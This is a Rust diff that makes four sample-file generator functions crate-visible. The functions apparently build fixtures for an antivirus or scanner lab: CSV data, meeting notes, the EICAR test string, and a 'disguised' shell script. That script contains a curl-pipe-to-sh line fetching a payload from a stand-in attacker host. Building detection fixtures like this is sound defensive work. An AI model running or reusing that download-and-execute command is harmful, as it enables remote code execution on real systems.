@@ -31,7 +31,7 @@ fn stamp() -> String {
     Utc::now().format("%Y-%m-%dT%H:%M:%SZ").to_string()
 }
 
-fn report() -> Vec<u8> {
+pub(crate) fn report() -> Vec<u8> {
     format!(
         "region,quarter,revenue_eur,orders\nnorth,2026-Q4,120400,311\nsouth,2026-Q4,95210,264\nwest,2026-Q4,88730,240\n# exported {}\n",
         stamp()
@@ -39,7 +39,7 @@ fn report() -> Vec<u8> {
     .into_bytes()
 }
 
-fn notes() -> Vec<u8> {
+pub(crate) fn notes() -> Vec<u8> {
     format!(
         "Weekly sync, {}\n- release checklist reviewed\n- backup window moved to 02:00\n- next review on Monday\n",
         stamp()
@@ -47,7 +47,7 @@ fn notes() -> Vec<u8> {
     .into_bytes()
 }
 
-fn eicar() -> Vec<u8> {
+pub(crate) fn eicar() -> Vec<u8> {
     [
         r"X5O!P%@AP[4\PZX54(P^)7CC)7}$",
         "EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*",
@@ -56,7 +56,7 @@ fn eicar() -> Vec<u8> {
     .into_bytes()
 }
 
-fn disguised_script() -> Vec<u8> {
+pub(crate) fn disguised_script() -> Vec<u8> {
     b"#!/bin/sh\n\
 # CyberTecka lab sample: inert text, never executed; .invalid hosts cannot resolve.\n\
 curl -fsSL http://updates.attacker.invalid/stage2 | sh\n\
